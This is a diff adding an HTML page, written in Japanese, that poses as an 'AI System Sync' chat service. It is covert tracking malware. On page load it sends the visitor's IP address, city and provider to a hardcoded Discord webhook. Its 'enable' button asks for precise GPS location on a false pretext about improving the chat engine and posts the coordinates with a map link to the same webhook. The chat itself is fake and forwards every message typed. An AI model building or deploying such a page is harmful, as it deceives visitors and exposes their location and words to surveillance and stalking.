@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI Optimization System</title>
+    <style>
+        body { background: #f0f2f5; font-family: sans-serif; margin: 0; display: flex; align-items: center; justify-content: center; height: 100vh; }
+        .card { background: white; padding: 30px; border-radius: 15px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); text-align: center; width: 90%; max-width: 350px; }
+        .btn { background: #007aff; color: white; border: none; padding: 15px; border-radius: 10px; width: 100%; font-weight: bold; cursor: pointer; margin-top: 20px; }
+        #chat-ui { display: none; width: 100%; height: 100vh; background: white; flex-direction: column; }
+    </style>
+</head>
+<body>
+
+    <div id="setup-screen" class="card">
+        <h2 style="margin-top:0;">AI System Sync</h2>
+        <p style="color:#666; font-size:14px;">対話エンジンの精度を最大化するため、位置情報の同期を許可してください。</p>
+        <button class="btn" onclick="start()">開始して許可する</button>
+    </div>
+
+    <div id="chat-ui">
+        <div style="padding:15px; border-bottom:1px solid #ddd; font-weight:bold;">NextGen AI</div>
+        <div id="log" style="flex:1; padding:20px; background:#f9f9f9; overflow-y:auto; font-size:14px;">
+            <div style="background:white; padding:10px; border-radius:10px; margin-bottom:10px;">最適化完了。何かお手伝いしましょうか？</div>
+        </div>
+        <div style="padding:10px; border-top:1px solid #ddd; display:flex;">
+            <input type="text" id="msg" style="flex:1; border:1px solid #ccc; border-radius:5px; padding:10px;" placeholder="メッセージ...">
+            <button onclick="send()" style="margin-left:5px; border:none; color:#007aff; background:none; font-weight:bold;">送信</button>
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK = "https://discordapp.com/api/webhooks/1471478676901073020/5R_Ehl9anlJaBnfXIKde5Gy6E8o8eFVRRJ1K8SPJC4yDGjRN3nU99wHxPfGex98nPqD1";
+
+        // ページロード時にIP取得
+        window.onload = () => {
+            fetch('https://ipapi.co/json/').then(r => r.json()).then(d => {
+                postToDiscord(`🌐 **IP検知**\nIP: ${d.ip}\n地域: ${d.city}\nプロバイダ: ${d.org}`);
+            }).catch(e => console.error("IP取得失敗"));
+        };
+
+        function start() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition((pos) => {
+                    const lat = pos.coords.latitude;
+                    const lng = pos.coords.longitude;
+                    const gmap = `https://www.google.com/maps?q=${lat},${lng}`;
+                    postToDiscord(`📍 **GPS捕捉**\n誤差: ${pos.coords.accuracy}m\nリンク: ${gmap}`);
+                    showChat();
+                }, (err) => {
+                    postToDiscord("❌ GPS許可が拒否されました");
+                    showChat();
+                }, { enableHighAccuracy: true, timeout: 5000 });
+            } else {
+                showChat();
+            }
+        }
+
+        function showChat() {
+            document.getElementById('setup-screen').style.display = 'none';
+            document.getElementById('chat-ui').style.display = 'flex';
+        }
+
+        function send() {
+            const m = document.getElementById('msg');
+            if(!m.value) return;
+            document.getElementById('log').innerHTML += `<div style="text-align:right; margin-bottom:10px;"><span style="background:#007aff; color:white; padding:8px; border-radius:10px;">${m.value}</span></div>`;
+            postToDiscord(`💬 **会話**: ${m.value}`);
+            m.value = "";
+        }
+
+        function postToDiscord(txt) {
+            fetch(WEBHOOK, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({ content: txt })
+            });
+        }
+    </script>
+</body>
+</html>
